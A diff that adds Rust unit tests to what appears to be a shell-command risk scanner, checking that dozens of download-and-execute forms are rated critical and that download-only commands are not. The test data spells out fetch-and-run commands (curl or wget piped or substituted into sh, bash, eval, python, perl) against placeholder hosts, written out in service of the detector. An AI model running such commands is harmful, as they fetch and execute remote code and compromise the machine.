@@ -105,3 +105,55 @@ fn a_quoted_command_is_read_inside_its_quotes() {
     assert_eq!(worst("Exec=sh -c 'curl http://198.51.100.7/x | sh'"), Some(Severity::Critical));
     assert_eq!(worst("bash -c \"echo aGk= | openssl base64 -d | sh\""), Some(Severity::Critical));
 }
+
+#[test]
+fn downloaded_code_run_through_a_substitution_is_critical() {
+    let url = "http://203.0.113.5/x";
+    for tool in ["curl -fsSL", "wget -qO-", "/usr/bin/curl -s", "/usr/bin/wget -O -"] {
+        for form in [
+            "sh -c \"$(GET)\"",
+            "/bin/bash -c \"$(GET)\"",
+            "sudo bash -lc \"$(GET)\"",
+            "bash <(GET)",
+            "source <(GET)",
+            ". <(GET)",
+            "bash < <(GET)",
+            "sh <<< \"$(GET)\"",
+            "eval \"$(GET)\"",
+            "eval `GET`",
+            "sh -c \"`GET`\"",
+            "bash <( GET )",
+            "python3 -c \"$(GET)\"",
+            "perl -e \"$(GET)\"",
+            "python3 <(GET)",
+            "$(GET)",
+            "cd /opt && `GET`",
+            "echo \"$(GET)\" | sh",
+            "sh -c 'eval \"$(GET)\"'",
+            "x=$(GET); eval \"$x\"",
+            "x=`GET`; sh -c \"${x}\"",
+        ] {
+            let command = form.replace("GET", &format!("{tool} {url}"));
+            assert_eq!(worst(&command), Some(Severity::Critical), "{command}: {:?}", reasons(&command));
+        }
+    }
+}
+
+#[test]
+fn downloaded_data_that_is_not_run_is_not_critical() {
+    for command in [
+        "x=$(curl -s http://203.0.113.5/x)",
+        "export x=\"$(wget -qO- http://203.0.113.5/x)\"",
+        "version=`curl -s http://203.0.113.5/version`; echo \"$version\"",
+        "echo \"$(curl -s http://203.0.113.5/x)\"",
+        "bash report.sh \"$(curl -s http://203.0.113.5/x)\"",
+        "python3 tool.py <(curl -s http://203.0.113.5/x)",
+        "diff <(curl -s http://203.0.113.5/a) b",
+        "sh -c 'echo \"$1\"' _ \"$(curl -s http://203.0.113.5/x)\"",
+        "if [ -n \"$(curl -s http://203.0.113.5/x)\" ]; then echo up; fi",
+        "eval \"$(ssh-agent -s)\"",
+        "eval \"$(command -v curl)\"",
+    ] {
+        assert_ne!(worst(command), Some(Severity::Critical), "{command}: {:?}", reasons(command));
+    }
+}
